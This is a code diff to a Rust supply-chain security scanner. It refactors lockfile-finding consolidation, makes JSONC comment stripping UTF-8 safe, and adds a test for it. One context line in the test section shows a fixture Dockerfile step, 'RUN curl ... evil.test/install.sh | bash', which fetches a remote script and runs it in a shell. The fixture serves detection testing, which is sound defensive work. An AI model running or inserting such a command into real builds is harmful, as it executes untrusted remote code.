@@ -84,6 +84,10 @@ fn is_dockerfile_name(file_name: &str) -> bool {
 /// and lockfile/manifest registry tampering vectors (`requirements*.txt`, `package-lock.json`,
 /// `Cargo.toml`, `Cargo.lock`).
 pub fn scan_content(rel_path: &str, content: &str) -> Vec<Finding> {
+    consolidate_lockfile_registry_findings(scan_content_unconsolidated(rel_path, content))
+}
+
+pub(crate) fn scan_content_unconsolidated(rel_path: &str, content: &str) -> Vec<Finding> {
     let Some(kind) = classify_supply_chain_path(rel_path) else {
         return Vec::new();
     };
@@ -109,10 +113,10 @@ pub fn scan_content(rel_path: &str, content: &str) -> Vec<Finding> {
         SupplyChainKind::CargoLock => scan_cargo_lock(rel_path, content, &mut findings),
         SupplyChainKind::Dockerfile => scan_dockerfile(rel_path, content, &mut findings),
     }
-    consolidate_lockfile_registry_findings(findings)
+    findings
 }
 
-fn consolidate_lockfile_registry_findings(findings: Vec<Finding>) -> Vec<Finding> {
+pub(crate) fn consolidate_lockfile_registry_findings(findings: Vec<Finding>) -> Vec<Finding> {
     // Group repeated `supply-chain/lockfile-unexpected-registry` findings within the same
     // lockfile by `(host, severity)` so a mirror-generated lockfile produces one clear
     // summary instead of hundreds/thousands of identical alerts.
@@ -1788,54 +1792,48 @@ fn extract_command_strings(val: &Value) -> Vec<String> {
 }
 
 /// Strip `//` line comments, `/* ... */` block comments, and trailing commas from JSONC
-/// (used by `.vscode/tasks.json` and `.devcontainer/devcontainer.json`).
-fn strip_jsonc(input: &str) -> String {
-    let bytes = input.as_bytes();
+/// (used by `.vscode/tasks.json`, `.devcontainer/devcontainer.json`, and AI JSONC configs).
+pub(crate) fn strip_jsonc(input: &str) -> String {
+    let src_chars: Vec<char> = input.chars().collect();
     let mut no_comments = String::with_capacity(input.len());
     let mut i = 0;
     let mut in_str = false;
 
-    while i < bytes.len() {
-        let ch = bytes[i];
+    while i < src_chars.len() {
+        let ch = src_chars[i];
         if in_str {
-            no_comments.push(ch as char);
-            if ch == b'\\' && i + 1 < bytes.len() {
+            no_comments.push(ch);
+            if ch == '\\' && i + 1 < src_chars.len() {
                 i += 1;
-                no_comments.push(bytes[i] as char);
-            } else if ch == b'"' {
+                no_comments.push(src_chars[i]);
+            } else if ch == '"' {
                 in_str = false;
             }
             i += 1;
             continue;
         }
 
-        if ch == b'"' {
+        if ch == '"' {
             in_str = true;
             no_comments.push('"');
             i += 1;
-        } else if ch == b'/' && i + 1 < bytes.len() && bytes[i + 1] == b'/' {
+        } else if ch == '/' && i + 1 < src_chars.len() && src_chars[i + 1] == '/' {
             i += 2;
-            while i < bytes.len() && bytes[i] != b'\n' {
+            while i < src_chars.len() && src_chars[i] != '\n' {
                 i += 1;
             }
-        } else if ch == b'/' && i + 1 < bytes.len() && bytes[i + 1] == b'*' {
+        } else if ch == '/' && i + 1 < src_chars.len() && src_chars[i + 1] == '*' {
             i += 2;
-            while i + 1 < bytes.len() && !(bytes[i] == b'*' && bytes[i + 1] == b'/') {
-                if bytes[i] == b'\n' {
+            while i + 1 < src_chars.len() && !(src_chars[i] == '*' && src_chars[i + 1] == '/') {
+                if src_chars[i] == '\n' {
                     no_comments.push('\n');
                 }
                 i += 1;
             }
-            i = (i + 2).min(bytes.len());
+            i = (i + 2).min(src_chars.len());
         } else {
-            // Preserve valid UTF-8 multibyte chars cleanly by advancing by char length.
-            let slice = &input[i..];
-            if let Some(c) = slice.chars().next() {
-                no_comments.push(c);
-                i += c.len_utf8();
-            } else {
-                break;
-            }
+            no_comments.push(ch);
+            i += 1;
         }
     }
 
@@ -2346,5 +2344,21 @@ RUN curl -fsSL https://evil.test/install.sh | bash
         let py_findings = scan_content("requirements.txt", pytorch_reqs);
         assert_eq!(py_findings.len(), 1);
         assert_eq!(py_findings[0].severity, Severity::Low);
+    }
+
+    #[test]
+    fn strip_jsonc_preserves_utf8_and_strips_comments_and_trailing_commas() {
+        let raw = r#"{
+            // line comment
+            "description": "café 🚀 // not a comment",
+            /* block
+               comment */
+            "items": ["über", "naïve",],
+        }"#;
+        let cleaned = strip_jsonc(raw);
+        let parsed: Value = serde_json::from_str(&cleaned).expect("valid cleaned json");
+        assert_eq!(parsed["description"], "café 🚀 // not a comment");
+        assert_eq!(parsed["items"][0], "über");
+        assert_eq!(parsed["items"][1], "naïve");
     }
 }
